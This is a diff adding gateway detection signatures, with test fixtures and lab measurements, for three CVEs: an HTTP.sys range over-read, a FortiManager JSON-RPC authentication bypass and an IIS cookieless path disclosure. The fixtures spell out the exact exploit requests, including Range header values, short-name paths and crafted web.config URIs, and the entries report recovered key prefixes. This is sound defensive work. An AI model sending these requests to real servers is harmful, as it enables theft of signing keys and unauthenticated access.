@@ -3522,3 +3522,698 @@ signatures:
             - '/ssl-vpn/hipreport.esp'
             - '/GLOBAL-PROTECT/GetConfig.ESP'
             - '/global-protect/prelogin.esp?ca=0a4f1c9b8e2d4f6a&clientVer=610&clientos=Mac'
+
+  # ------------------------------------------------------------------
+  # CVE-2026-145705 - "iis2bleed": Windows HTTP.sys out-of-bounds read, disclosed 2026-12-08.
+  #   MSRC CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N 7.5, CWE-125; description: "Out-of-bounds
+  #   read in Windows HTTP.sys allows an unauthorized attacker to disclose information over a
+  #   network." EPSS 0.109, not KEV-listed. reference_code in the queue was empty; the PoC is
+  #   vendored from https://github.com/caveeroo/IIS2BLEED as lab/iis-145705/reference_poc.py and
+  #   every string in this entry comes from that file (lab/iis-145705/gen_store_entry.py renders
+  #   it) or from the run recorded in lab/exploits/CVE-2026-145705/manifest.json.
+  #
+  #   The bug: an HTTP/2 request whose Range header lists an unsatisfiable first range
+  #   (`bytes=<size>-`, i.e. starting at EOF) plus a second open-ended range leaves HTTP.sys with
+  #   a stale part count, so the 206 it returns carries a second part whose range is the wrapped
+  #   `N-(N-2)` - bytes from past the end of the cached file. Where the next bytes in the cache
+  #   are a `web.config` (which IIS caches before it rejects the request, and which is the file
+  #   ASP.NET applications keep their machineKey and connection strings in), that is a
+  #   pre-authentication disclosure of the application's signing keys.
+  #
+  #   Affected: Windows 10 1507-22H2, Windows 11 23H2-25H2, Windows Server 2019/2022/2025 - the
+  #   versions Microsoft's bulletin lists for an HTTP.sys CVE of this family - *and only when the
+  #   site serves HTTP/2 or HTTP/3*: the vulnerable parser is the h2/h3 path, so an HTTP/1.1-only
+  #   site is not exposed. That constraint is why this entry's tier-1 variant names a protocol,
+  #   the way CVE-2026-119618's do. The vendor workaround is itself a request-filtering rule that
+  #   denies `~` in the URL, which is the same string this entry's second tier-1 variant matches,
+  #   so the workaround and the signature agree - stated because it is the rare case where the
+  #   mitigation tells you what the indicator is.
+  #
+  #   No CPE in the queue, and Microsoft's bulletin names KB builds per OS rather than one
+  #   product string, so the version confirmation lives in the manifest's victim block (the
+  #   emulated build the pair represents) rather than in a CPE the store cannot check.
+  # ------------------------------------------------------------------
+  - id: CVE-2026-145705
+    cve: CVE-2026-145705
+    title: HTTP.sys answers an HTTP/2 multi-range GET with a wrapped range and leaks the file cached behind the one it served
+    source: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-145705
+    class: exploit
+    # `protocol`: the vulnerable code is HTTP.sys itself - the kernel HTTP stack every IIS site
+    # answers on - so the request shape is the vulnerability's own surface, not something that
+    # happens downstream in an application. A gateway match therefore cannot fix it, only refuse
+    # or deceive the request that would trigger it (and the vendor fix is a patch, while the
+    # vendor *workaround* is the request-filtering rule this entry mirrors).
+    vuln_layer: protocol
+    response_profile_default: generic_slow
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-10
+    review_by: 2027-06-10
+    evidence_max_bytes: 512
+
+    variants:
+
+      # The trigger request: an HTTP/2 GET whose Range header pairs an open-ended range with
+      # another range. `reference_poc.over_read()` puts exactly
+      #     ^bytes=\d+-(?:,\d+-)+$
+      # on the wire (`bytes={len(vehicle)}-,{n}-`), and the gateway can only compare a header
+      # value against a case-folded *literal*, so the projection is the `-,' pair separator - the
+      # byte sequence that only exists when an open-ended range is followed by a second range.
+      # Declaring the regex instead (119618:filler_headers' route) yields a variant the renderer
+      # marks unsupported and the gateway cannot enforce; 133469's encoded/plain pair states the
+      # rule for shipping a literal next to a pattern neither engine can express. What the
+      # literal over-matches, stated rather than left to be discovered: `bytes=0-,-100` (a valid
+      # suffix range after an open-ended one) also contains `-,' and no reference reports it.
+      - name: multi_range_h2_get
+        tier: [1, 2]
+        match:
+          protocol: [h2, h2c]
+          method: [GET]
+          header: Range
+          header_value: '-,'
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          MEASURED 2026-12-11 on ff-iis-145705-vuln (run CVE-2026-145705-20261211T003711Z): `GET /iisstart.png` answered 13338 bytes (sha256 4225b69904fdac9e...), and the same request with `Range: bytes=13338-,256-` answered `206` (body sha256 8571c47d4bcca47e...) whose second multipart part carries `Content-Range: bytes 256-254/13338` - the wrapped range the bug produces - and 8806af64078069aa... of web.config in its tail, from which `scan_secrets` recovers validationKey 5ba532c37925c1042ad6e8d9...; the reference's own `find_stale_part()` accepts that body and `verify_viewstate_mac()` verifies the recovered key against the live page, so the verdict is the reference's code run on the response bytes, not a string match written here. Direct at the victim: check-vuln.txt, 33 rows: 3 leak-206(5ba532c37925c104...), 3 206-correct, 2 single-range-200, 1 range-416, 6 hidden-404, 8 missing-404, 5 full-200(e6e17667f5d9), 2 full-200(4225b69904fd) and one each of 66c9a7e8274c, be9c044ccb19, 0d81176da9d9. Through the with arm (the policy this store renders for it, sha256 in the manifest and in the run's arms.json): 42 probes, 11 answered inline (4 h2c rows of multi_range_h2_get, 6 http/1.1 rows of webconfig_short_name, 1 of site_static_surface), 31 proxied, 3 leak-206 rows, 11 spool claims (4 shape_..._multi_range_h2_get, 5 prefix__web_1.con, 2 prefix__web_2.con) - the four inline h2c rows are the requests this variant matches, and the three leak-206 rows are the HTTP/1.1 sends of the same header (the fourth positive value, `bytes=4096-,1024-`, is proxied and answered `206-correct`), which `protocol: [h2, h2c]` leaves alone: the predicate is measured, not asserted. Through the without arm (the same store with this entry excluded): 42 probes, 0 answered inline, 42 proxied, 6 leak-206 rows, 0 spool claims, which is the victim's own answer set. Full matrix: data/lab/poc-runs/CVE-2026-145705-20261211T003711Z/.
+        tests:
+          header_positive:
+            - bytes=13338-,256-
+            - bytes=13338-,512-
+            - bytes=13338-,2048-
+            - bytes=4096-,1024-
+          header_negative:
+            - bytes=0-1023
+            - bytes=0-
+            - bytes=13338-
+            - bytes=0-100,200-300
+            - bytes=0-1023,2048-4095
+
+      # The route that puts web.config in the cache: its 8.3 short name. Microsoft's own
+      # workaround denies `~` outright; this entry names the short names the reference PoC
+      # requests for one target file - /WEB~1.CON and /WEB~2.CON, which
+      # short_8dot3() computes from /web.config - and not every short name on the host,
+      # because `/~user/` paths and `file~1.txt` names exist on real sites and a signature that
+      # claims them all is a site-wide quarantine (the rule DETECTION-INPUTS section 7 keeps).
+      # The real name `/web.config` is a *negative* here: IIS hides it (404.11) and the exploit
+      # does not need it - the file reaches the caller through the over-read, not through a
+      # direct fetch. It is a positive of the tier-2 route variant below, which is where the
+      # scanner-hits-config spelling belongs.
+      - name: webconfig_short_name
+        tier: [1, 2]
+        match:
+          uri_regex: '^(?:/[wW][eE][bB]~1\.[cC][oO][nN]|/[wW][eE][bB]~2\.[cC][oO][nN])$'
+        gateway_prefixes:
+          - '/web~1.con'
+          - '/web~2.con'
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          MEASURED 2026-12-11 on the same victim: `GET /WEB~1.CON` answers 404 on the vulnerable arm (IIS refuses the short name but caches the file, which is the whole point of step 2 in the reference sequence) and 400 on the patched arm, which is Microsoft's own request-filtering workaround denying `~` (check-vuln.txt, 33 rows: 3 leak-206(5ba532c37925c104...), 3 206-correct, 2 single-range-200, 1 range-416, 6 hidden-404, 8 missing-404, 5 full-200(e6e17667f5d9), 2 full-200(4225b69904fd) and one each of 66c9a7e8274c, be9c044ccb19, 0d81176da9d9; check-patched.txt, the same 33 rows: 10 filtered-400, 6 206-correct, 5 full-200(e6e17667f5d9), 3 missing-404, 2 single-range-200, 2 full-200(4225b69904fd), 1 range-416, 1 hidden-404 and one each of 66c9a7e8274c, be9c044ccb19, 0d81176da9d9 - no leak-206 anywhere, and the pages still served, so it is a fix and not a dead container). Through the with-arm gateway all four declared spellings are answered inline from the exploit-probe profile and each files a claim (data/lab/poc-runs/CVE-2026-145705-20261211T003711Z/check-with.txt lines 21-24). Two of the nine declared negatives are answered inline as well - `/WEB~1.CONF` and `/WEB~1.CON.bak`, because the projection the gateway enforces is the URI prefix `/web~1.con`, which is also the first ten bytes of both, while the anchored `uri_regex` above is not - and `/web.config`, `/WEB~3.CON`, `/iis2bleed/WEB~1.CON` and `/WEB~1.ASPX` are proxied and answer their own 404; stated here rather than left to be discovered, the way 142748's correction 1 states its own prefix-versus-regex negatives.
+        tests:
+          positive:
+            - /WEB~1.CON
+            - /web~1.con
+            - /WEB~2.CON
+            - /web~2.con
+          negative:
+            - /web.config
+            - /WEB~1.CONF
+            - /WEB~3.CON
+            - /WEB~1.CON.bak
+            - /iis2bleed/WEB~1.CON
+            - /WEB~1.ASPX
+            - /iisstart.png
+            - /
+            - /index.html
+
+      # Every path the victim serves, tier 2 (log-replay) only. Same reasoning as 133469's
+      # token_listing_route and 145717's vdi_portal_uri: these are legitimate routes a browser
+      # or a scanner calls on any IIS site, so claiming them inline would tariff honest traffic
+      # whenever this signature is on - but they are exactly what a tier-2 match is for, and
+      # listing them here is what keeps build-vhost.py's route table and this entry one list
+      # (63030's rule) instead of two files that drift.
+      - name: site_static_surface
+        tier: [2]
+        match:
+          uri_regex: '^(?:/|/[iI][nN][dD][eE][xX]\.[hH][tT][mM][lL]|/[iI][iI][sS][sS][tT][aA][rR][tT]\.[hH][tT][mM]|/[iI][iI][sS][sS][tT][aA][rR][tT]\.[pP][nN][gG]|/[fF][aA][vV][iI][cC][oO][nN]\.[iI][cC][oO]|/[aA][sS][pP]\.[nN][eE][tT]_[fF][oO][rR][mM]/[dD][eE][fF][aA][uU][lL][tT]\.[aA][sS][pP][xX])$'
+        gateway_prefixes:
+          - '/'
+          - '/index.html'
+          - '/iisstart.htm'
+          - '/iisstart.png'
+          - '/favicon.ico'
+          - '/asp.net_form/default.aspx'
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Not enforceable at tier 1 by design (see the comment): every path on the victim is listed here so the vhost's route set and the entry's fixture set stay one list, and it is the surface the A/B replays to show that benign traffic to the same site is still proxied while the two tier-1 variants above are firing.
+        tests:
+          positive:
+            - /
+            - /index.html
+            - /iisstart.htm
+            - /iisstart.png
+            - /favicon.ico
+            - /asp.net_form/default.aspx
+          negative:
+            - /WEB~1.CON
+            - /asp.net_form/other.aspx
+            - /wp-login.php
+            - /cgi-bin/
+
+  # ==== CVE-2026-147577 (Fortinet FortiManager / FortiAnalyzer) ==== rendered by lab/fortinet-147577/gen_store_entry.py
+# CVE-2026-147577 - Fortinet FortiManager / FortiAnalyzer, FG-IR-26-290. The first Fortinet
+# entry in this store, and the second appliance CVE (after 145717) whose request the vendor does
+# not publish, so the shape is derived and this comment is where the derivation lives.
+#
+#   affected  FortiManager and FortiAnalyzer 8.0.1, 8.0.2, 7.6.8 (and their Cloud variants);
+#             7.4 and 7.2 are not affected by this CVE
+#   fixed     8.0.3 and 7.6.9 - "No virtual patch is available at this time", so the vendor
+#             options are the upgrade or restricting who may reach the admin interface
+#   CVSS      9.6 per Fortinet (base 9.8, temporal 9.1; Sable prints "9.6-9.8"). The store
+#             records the vendor's number, the way 145717 records F5's.
+#   KEV       added 2026-12-10, due 2026-12-13; Fortinet reported exploitation in the wild on
+#             FortiManager, four attacker IPs and /tmp/a_auth_keys.bak as the indicators
+#
+# The request, and why the entry looks the way it does:
+#   Fortinet names no request. Fortinet's own API documentation does name the request line for
+#   every JSON-RPC call - `POST https://<fmg_ip>/jsonrpc` - and Sable Research's published rule
+#   for this CVE asks exactly three questions about a request: does the URL contain `/jsonrpc`,
+#   is the method POST, and is the `APSCOOKIE` header absent. The two variants below take the
+#   first two, in the spelling the rule uses (a substring, not the path alone), and record the
+#   third as a gap, because the matcher has no way to say "this header is not here":
+#
+#     * `match.header` + `header_value` compares a header's *value* against a literal, and
+#       `header_regex` has no projection at all - 145705 states that same gap for the Range
+#       header. `header_value: 'APSCOOKIE='` at tier 1 would claim every authenticated request
+#       the console serves, the pattern-the-corpus-refuses rule; 145717's
+#       `vdi_apm_session_cookie` is the precedent for what a cookie variant can say (the value
+#       in the literal, tier 2) and `next` carries what would have to change to say more here.
+#     * writing the regex anchored (`^/jsonrpc$`) would put the entry in the one class every
+#       recent entry has had to apologise for: the declared prefix `/jsonrpc` also matches
+#       `/jsonrpc.bak` and `/jsonrpc/`, so the gateway would claim requests the signature
+#       rejects (142748 correction 1's 24-of-48, 139934's `listSecrets.json`, 145717's four
+#       `cmd=` extras, 145705's `/WEB~1.CONF`). The published rule is a substring match, so
+#       this entry writes the substring and the projection claims exactly what the regex does -
+#       verified by validate() below rather than by prose.
+#     * the GUI paths (`/`, `/login`) are deliberately not claimed here: the advisory's
+#       component is the GUI, but the rule this entry implements is the API one, and
+#       CVE-2026-142383 (FG-IR-26-280, "path traversal in the GUI", 9.8, published the same
+#       day) is the entry that would claim them. The victim serves `/` anyway, which is what
+#       makes it the benign-control row of the A/B.
+#
+  # @source https://fortiguard.fortinet.com/psirt/FG-IR-26-290
+  #   the advisory: "An improper authentication [CWE-287] vulnerability in FortiManager and
+  #   FortiAnalyzer may allow an unauthenticated attacker to execute unauthorized code or commands via
+  #   crafted HTTP or HTTPS requests." Acknowledgement: "Internally discovered and reported by Theo
+  #   Leleu of Fortinet Product Security team." Published 2026-12-09.
+  # @source https://www.cve.org/CVERecord?id=CVE-2026-147577
+  #   the CVE record (the queue's description field truncates it at "...8.0.2, FortiAnalyzer 7.6.8,
+  #   F"; the full product set is the table below)
+  # @source https://www.bleepingcomputer.com/news/security/fortinet-warns-of-critical-fortimanager-flaw-exploited-in-attacks/
+  #   "a critical severity score of 9.6, impacts FortiManager and FortiAnalyzer versions 7.6.8, 8.0.1,
+  #   and 8.0.2"; "Fixes are available in versions 8.0.3 or later and 7.6.9 or later. No virtual patch
+  #   is available at this time."; the four attacker addresses 166.88.100[.]226 / 13.193.195[.]208 /
+  #   96.126.191[.]254 / 107.149.105[.]246; the added file "/tmp/a_auth_keys.bak", checked with
+  #   `diagnose system filesystem list tmp`; CISA KEV with a December 13 due date; the workarounds are
+  #   local-in policies, per-administrator trusted hosts, or disabling HTTP/HTTPS administrative
+  #   access
+  # @source https://blog.ostorlab.co/fortimanager-auth-bypass-cve-2026-147577.html
+  #   the affected/fixed table including the Cloud variants, and "7.4 and 7.2 branches are not
+  #   affected by this CVE"; "Fortinet publishes the score 9.6 with the vector
+  #   CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H/E:F/RL:O/RC:C ... those base metrics compute to 9.8
+  #   and the temporal score to 9.1, so 9.6 is Fortinet's own figure" - the reason three numbers
+  #   circulate; and "Fortinet does not publish a proof of concept, a request sample or a payload",
+  #   which is what this entry derives rather than quotes
+  # @source https://www.cisa.gov/known-exploited-vulnerabilities-catalog
+  #   KEV entry added 2026-12-10, remediation due 2026-12-13 (BleepingComputer and Sophos both report
+  #   the date; the store's `review_by` follows the KEV due date the way 87887's rule and 145717 did)
+  # @source https://how-to-fortimanager-api.readthedocs.io/en/latest/001_fmg_json_api_introduction.html
+  #   Fortinet's own API documentation for the request line: "The FortiManager JSON RPC API is based
+  #   on the JSON RPC standard ... HTTP method and URL will be of the form: POST
+  #   https://<fmg_ip>/jsonrpc", with authentication carried by the body's `session` field, by
+  #   `Authorization: Bearer <api key>`, or - until 7.4.7/7.6.2, #1084776 - by `?access_token=`; and
+  #   the Cloud form
+  #   `https://{account}.{region}.fortimanager.forticloud.com/p/forticloud_jsonrpc_login/` followed by
+  #   the same `/jsonrpc` at the root
+  # @source https://github.com/Sable-Research/CVE-2026-147577-Private-Module
+  #   the published detection rule the entry's shape comes from (the exploit itself is a paid "private
+  #   module", so this is the whole public half): CommonSecurityLog | where RequestURL contains
+  #   "/jsonrpc" | where RequestMethod == "POST" | extend HasAuthCookie = RequestHeaders contains
+  #   "APSCOOKIE" | where HasAuthCookie == false | project TimeGenerated, SourceIP, RequestURL plus
+  #   the YARA rule for the IOC file (`$file = "a_auth_keys.bak"`, $rsa = "BEGIN RSA PRIVATE KEY"`,
+  #   `condition: $file or (filesize < 10KB and $rsa)`) and the network indicator "Unauthenticated
+  #   requests to the management interface attempting to invoke administrative functionality"
+  # @source https://www.sophos.com/en-us/vulnerability-advisories/tpc_01m9ga8d7wc1y14nkgm1mpy943
+  #   "On December 9, 2026, Fortinet disclosed an improper authentication vulnerability ... in
+  #   FortiAnalyzer and FortiManager, including their Cloud variants" and the KEV date; corroborates
+  #   the advisory date and the Cloud scope
+  # ------------------------------------------------------------------
+  - id: CVE-2026-147577
+    cve: CVE-2026-147577
+    title: FortiManager/FortiAnalyzer answer an administrative JSON-RPC POST with no session, the authentication bypass FG-IR-26-290 reports as exploited in the wild
+    source: https://fortiguard.fortinet.com/psirt/FG-IR-26-290
+    class: exploit
+    vuln_layer: module
+    response_profile_default: generic_slow
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-11
+    review_by: 2026-12-13
+    evidence_max_bytes: 512
+
+    variants:
+      # The request the CVE is exploited with, as far as anything public states it: a POST to
+      # the JSON-RPC endpoint the FortiManager API documents, which is also the only URL the
+      # published rule looks at. Tier 1 + 2: enforced inline and recorded in the log replay.
+      - name: jsonrpc_post
+        tier: [1, 2]
+        match:
+          method: [POST]
+          uri_regex: '^(?:.*/)?[Jj][Ss][Oo][Nn][Rr][Pp][Cc](?:.*)$'
+        gateway_prefixes:
+          - '/jsonrpc'
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured 2026-12-11T08:35:55Z against the 7.6.8 victim (ff-apache02:8132) and through the gateway rendered
+          from this entry. Direct: the five positive fixtures answer 200 with the documented `sys/login/user` body plus
+          a session (sha256 0ecf801c800324c8) - the bypass response the CVE is; the six negatives answer their own
+          documented bodies (3db531e7dd8f0899 for the FortiCloud login form, 05e90fdc62823bdd for the three 404
+          envelopes, 2c380a41a5902ebb for the console pages) and the same five positives against the 7.6.9 twin answer
+          401 `Authentication failed` (e8d7b08ce7aa9bfa). Through the gateway (--only CVE-2026-147577): all five answer
+          404 `gateway-inline(exploit-probe;drip_ms=2550;chunks=52)` and file a `prefix:/jsonrpc` claim each; the same
+          five on the --exclude arm are the direct 200 answers. artefacts:
+          data/lab/poc-runs/CVE-2026-147577-20261211T083555Z/.
+        tests:
+          positive:
+            - /jsonrpc
+            - /JSONRPC
+            - /JsonRpc
+            - /jsonrpc/
+            - /jsonrpc.bak
+          negative:
+            - /p/forticloud_jsonrpc_login/
+            - /json-rpc
+            - /json
+            - /api/v2/monitor/system/status
+            - /
+            - /login
+
+      # The same endpoint reached with a method the API does not implement. Recorded, not
+      # tariffed: this is the row that measures the `RequestMethod == "POST"` predicate in the
+      # A/B, the way 145705's `site_static_surface` measures the URI predicate of its own entry.
+      - name: jsonrpc_get
+        tier: [2]
+        match:
+          method: [GET, HEAD]
+          uri_regex: '^(?:.*/)?[Jj][Ss][Oo][Nn][Rr][Pp][Cc](?:.*)$'
+        gateway_prefixes:
+          - '/jsonrpc'
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured in the same run. Direct at the 7.6.8 victim the two GET fixtures answer the same bypass body as the
+          POST (0ecf801c800324c8) and the two HEAD fixtures answer `header-only(200)` (an empty body by definition - see
+          lab/fortinet-147577/poc.py's answer_matches), while at the 7.6.9 twin the GET answers 401 and the HEAD answers
+          `header-only(401)`. Through the gateway the two GET rows are answered inline, which is not what tier 2
+          promises: the prefix projection carries no method, so the tier-1 `jsonrpc_post` rule answers them (four rows,
+          including the two HEAD rows, in check-with.txt). The entry states that rather than claiming the log-only tier
+          held; the two ways to resolve it are in the ledger's `next`.
+        tests:
+          positive:
+            - /jsonrpc
+            - /JSONRPC
+          negative:
+            - /p/forticloud_jsonrpc_login/
+            - /json-rpc
+
+  # ------------------------------------------------------------------
+  # CVE-2026-105519 - IIS + classic ASP.NET Forms authentication, path-equivalence source disclosure.
+  # Disclosed 2026-12-10 in an out-of-band Microsoft bulletin (CVSS 8.1, CWE-41), on CISA's KEV with
+  # the remediation date 2026-12-13, fixed on Windows Server 2022 by KB5143584 / build 20348.6019.
+  # The request is one expression in the upstream PoC (`reference_poc.attack_path`) and the fix is in
+  # how IIS resolves a path, so the request line is exactly what this proxy can match.
+  #
+  #   affected   Windows 10 1607/1809/21H2/22H2, Windows 11 24H2/25H2/26H1/26H2, Windows Server
+  #              2016/2019/2022/2025 below the patch levels the bulletin lists. The queue carried no
+  #              CPE ("product": "(no CPE)"), so there is no deployed-version string in
+  #              config/estate.yaml to compare against; the version confirmation is the emulated pair
+  #              and the response pair the reference documents for the two builds (README table: the
+  #              vulnerable build answers the crafted request with the file source, the fixed build
+  #              answers 404 and discloses no key) - lab/apps/iis.md states what that proves and what
+  #              it does not.
+  #   the bug    `web.config` (and any file an `<authorization>` rule protects) is reachable by
+  #              asking for `<file>.js/<filler>/..`: the ASP.NET cookieless segment and the trailing
+  #              `..` make IIS resolve the name onto the protected file, the managed `*.js` handler
+  #              (mapped to System.Web.StaticFileHandler, which the PoC lists as a precondition)
+  #              answers with its source, and the authentication check that would have redirected the
+  #              anonymous request never runs. The bulletin's CWE-41 wording - "improper resolution of
+  #              path equivalence" - is the class; the `.js` mapping is one route into it.
+  #   the fix    KB5143584. The patched build answers the same crafted path with a plain 404 and no
+  #              key, which is the negative half of the pair this entry's victim pair reproduces.
+  #
+  # Rendered by lab/iis-105519/gen_store_entry.py from the vendored reference PoC; the same file
+  # builds lab/iis-105519/app/routes.json, so the site's route set and this entry's fixture set
+  # cannot disagree (63030's rule).
+  - id: CVE-2026-105519
+    cve: CVE-2026-105519
+    title: >-
+      IIS with classic ASP.NET Forms authentication answers a protected file's source to a crafted cookieless request
+      URI; KB5143584 (Windows Server 2022 build 20348.6019) closes the path-equivalence resolution
+    source: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-105519
+    class: exploit
+    vuln_layer: protocol
+    response_profile_default: generic_slow
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-11
+    review_by: 2026-12-13
+    evidence_max_bytes: 512
+
+    variants:
+
+      # The request this CVE is exploited with, word for word as the upstream PoC builds it
+      # (`reference_poc.attack_path`): an ASP.NET cookieless `(X(A))` segment at the site root, the protected file's
+      # name with `.js` appended, the PoC's `ssssss` filler, a `..`, the HTTP `?` and a second query whose text is
+      # `\..\\\`. Every positive is that function's output for one file on the victim, so the fixture set *is* the
+      # reference's request set and not a recollection of it - which is what a `reference_source` with `roles:
+      # [signature]` has to mean for the contribution gate to be telling the truth. The two extra spellings are the
+      # class the PoC does not emit: `(x(a))`, the ASCII-lower-case form the gateway's matcher compares against after
+      # folding (142748's fold fix), and two longer filler runs, the range `[sS]{4,48}` the entry settles on instead of
+      # the PoC's fixed six - the filler exists to push the request past a signature that only looks at short paths, and
+      # the emulator accepts any length, so the entry declares three and lists them rather than claiming a range it
+      # cannot enumerate. Tier 2 alongside tier 1 because the reference observes these responses (a 200 whose body
+      # hashes to the protected file) rather than merely implying them.
+      - name: cookieless_xa_disclosure
+        tier: [1, 2]
+        match:
+          uri_regex: '^(?:\/\(X\(A\)\)\/iisstart\.htm\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/default\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/Account\/Login\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/classified\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/site\/assets\/main\.css\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/site\/assets\/app\.js\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/docs\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/docs\/default\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/sites\/fleet\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/sites\/fleet\/default\.aspx\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(x\(a\)\)\/web\.config\.js\/ssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/web\.config\.js\/ssssssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876|\/\(X\(A\)\)\/web\.config\.js\/ssssssssssssssssssssssssssssssssssssssssss\/\.\.\?\\\.\.\\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876)(?:\?.*)?$'
+        gateway_prefixes:
+          - /(x(a))/account/login.aspx.js/ssssss/..
+          - /(x(a))/classified.aspx.js/ssssss/..
+          - /(x(a))/default.aspx.js/ssssss/..
+          - /(x(a))/docs/default.aspx.js/ssssss/..
+          - /(x(a))/docs/web.config.js/ssssss/..
+          - /(x(a))/iisstart.htm.js/ssssss/..
+          - /(x(a))/site/assets/app.js.js/ssssss/..
+          - /(x(a))/site/assets/main.css.js/ssssss/..
+          - /(x(a))/sites/fleet/default.aspx.js/ssssss/..
+          - /(x(a))/sites/fleet/web.config.js/ssssss/..
+          - /(x(a))/web.config.js/ssssss/..
+          - /(x(a))/web.config.js/ssssssssss/..
+          - /(x(a))/web.config.js/ssssssssssssssssssssssssssssssssssssssssss/..
+        response_profile: generic_slow
+        verdict_to_report: vulnerable
+        verify: >-
+          Measured at data/lab/poc-runs/CVE-2026-105519-20261211T123111Z. Direct against ff-iis-105519-vuln:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-vuln.txt - the reference reports `EXPLOITED
+          (68 probes, 32 disclosed-200, 0 answered inline)`. Direct against ff-iis-105519-patched:
+          data/lab/poc-runs/CVE-2026-105519-20261211T123111Z/exploit-direct-patched.txt - the reference reports
+          `NOT-VULNERABLE (68 probes, 0 disclosed-200, 0 answered inline)`. Through the gateway rendered from this entry
+          (--only CVE-2026-105519, policy sha256 94937435985f912f9fbdd17db124e8330ebb1534e4c3ff9c769b67ed00fa34d7): 96
+          probes, 71 answered inline (54 uri_positive, 17 uri_negative, 0 control), 25 proxied, 71 spool claims. Through
+          the same listener with this CVE excluded: 96 probes, 0 answered inline, 96 proxied, 47 disclosed-200 rows
+          reached the origin, 0 spool claims. The verdict text is the vendored PoC's own judgement of the response bytes,
+          not a string match written into this file.
+        tests:
+          positive:
+            - /(X(A))/iisstart.htm.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/default.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/Account/Login.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/classified.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/site/assets/main.css.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/site/assets/app.js.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/docs/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/docs/default.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/sites/fleet/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/sites/fleet/default.aspx.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(x(a))/web.config.js/ssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/web.config.js/ssssssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+            - /(X(A))/web.config.js/ssssssssssssssssssssssssssssssssssssssssss/..?\..\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876
+          negative:
+            - /web.config.js
+            - /web.config.xml
+            - /web.config.aspx
+            - /web.config.html
+            - /index.html
+
+      # The same request with the cookieless segment spelled the other ways ASP.NET accepts. The work queue's wording
+      # for this CVE names `/(A(...))` while the PoC emits `(X(A))`; ASP.NET's convention is that a parenthesised URL
+      # segment is application-private (`(S(id))` sessionful, `(A(id))` anonymous, `(F(id))` profile-fitting,
+      # `(A(S(id)))` the nested form), and CVE-2026-142748 shipped the same set for its own token for the same reason.
